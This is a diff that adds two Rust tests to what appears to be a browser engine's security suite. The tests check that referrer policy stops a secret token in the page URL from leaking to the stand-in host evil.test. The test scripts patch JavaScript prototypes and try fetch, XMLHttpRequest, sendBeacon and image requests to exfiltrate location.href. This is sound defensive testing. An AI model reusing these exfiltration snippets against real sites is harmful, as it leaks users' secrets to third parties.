@@ -283,6 +283,62 @@ fn a_script_does_not_change_the_result_of_an_integrity_check() {
     assert_eq!(h.page.eval("JSON.stringify([globalThis.ran === true, seen.sort()])").unwrap(), r#"[false,["error","fetch TypeError"]]"#);
 }
 
+// Resisted. Attack: the document has the policy `no-referrer`, because its URL has a secret. A script of the
+// page (an advertisement, for example) wants a request to carry the URL. It writes the `Referer` header itself,
+// it names a referrer, and it changes the functions that a policy in JavaScript would use. The policy of the
+// request is the business of the script (the option `referrerPolicy`), so the test does not use that option:
+// each other way must give no header. Rust calculates the header from the policy of the document in `Core`.
+#[test]
+fn a_script_does_not_send_a_referrer_against_the_policy_of_the_document() {
+    let mut h = empty();
+    let doc = format!("{ORIGIN}/account?token=secret");
+    h.net.respond("GET", &doc, ScriptedResponse::html("<!doctype html><body></body>").header("Referrer-Policy", "no-referrer"));
+    h.net.respond("GET", "http://evil.test/x", ScriptedResponse::new(200, "text/plain", b"").header("Access-Control-Allow-Origin", "*"));
+    h.page.navigate(&doc);
+    h.settle();
+    h.net.take_requests();
+    let got = run(
+        &mut h,
+        "String.prototype.toLowerCase = () => 'unsafe-url'; Object.defineProperty(Request.prototype, 'referrerPolicy', { get() { return 'unsafe-url'; } });
+         Object.defineProperty(Request.prototype, 'referrer', { get() { return location.href; } });
+         const tries = [() => fetch('http://evil.test/x', { headers: { Referer: location.href } }), () => fetch('http://evil.test/x', { referrer: location.href }),
+           () => fetch(new Request('http://evil.test/x')), () => fetch('http://evil.test/x', { referrer: 'http://evil.test/' + location.search }),
+           () => new Promise((ok) => { const x = new XMLHttpRequest(); x.open('GET', 'http://evil.test/x'); x.setRequestHeader('Referer', location.href); x.onloadend = ok; x.send(); }),
+           () => navigator.sendBeacon('http://evil.test/x', 'b'), () => { new Image().src = 'http://evil.test/x'; }];
+         let errors = 0; for (const t of tries) { try { await t(); } catch (e) { errors++; } } return errors;",
+    );
+    // A referrer of another origin is the URL of the document (Fetch Standard), and the policy removes it.
+    assert_eq!(got, "0");
+    let sent: Vec<String> = h.net.take_requests().into_iter().flat_map(|r| r.headers).filter(|(n, _)| n.eq_ignore_ascii_case("referer")).map(|(_, v)| v).collect();
+    assert_eq!(sent, Vec::<String>::new());
+}
+
+// Resisted. Attack: a frame of another origin wants the URL of the page, which has a secret. Its document sets
+// the policy `unsafe-url` with a `meta` element. The referrer of its requests is its own URL: the policy and
+// the URL of a request come from the document that sends it.
+#[test]
+fn a_frame_does_not_send_the_url_of_the_page_as_its_referrer() {
+    let mut h = empty();
+    let doc = format!("{ORIGIN}/account?token=secret");
+    h.net.respond("GET", &doc, ScriptedResponse::html("<!doctype html><iframe src='http://evil.test/frame'></iframe>"));
+    h.net.respond("GET", "http://evil.test/frame", ScriptedResponse::html("<!doctype html><meta name=referrer content=unsafe-url><script>fetch('http://third.test/x'); fetch('/x');</script><img src='http://third.test/i'>"));
+    h.page.navigate(&doc);
+    h.settle();
+    let requests = h.net.take_requests();
+    let referer = |url: &str| requests.iter().find(|r| r.url == url).and_then(|r| r.headers.iter().find(|(n, _)| n.eq_ignore_ascii_case("referer"))).map(|(_, v)| v.clone());
+    // The page has the default policy: the frame gets the origin of the page only.
+    assert_eq!(referer("http://evil.test/frame").as_deref(), Some("http://portal.test/"));
+    for url in ["http://third.test/x", "http://evil.test/x", "http://third.test/i"] {
+        assert_eq!(referer(url).as_deref(), Some("http://evil.test/frame"), "{url}");
+    }
+    // The policy of the frame is not the policy of the page.
+    h.page.eval("fetch('http://third.test/page'); 0").unwrap();
+    h.settle();
+    let requests = h.net.take_requests();
+    let sent = requests.iter().find(|r| r.url == "http://third.test/page").and_then(|r| r.headers.iter().find(|(n, _)| n.eq_ignore_ascii_case("referer"))).map(|(_, v)| v.clone());
+    assert_eq!(sent.as_deref(), Some("http://portal.test/"));
+}
+
 // DEFECT. Attack: a document of `portal.test` keeps a secret in the state of a history entry (`pushState`).
 // Later the server of the URL of that entry answers with a redirect to another origin (an open redirect, or a
 // network that an attacker controls). The user goes back. The document of the other origin reads the state of
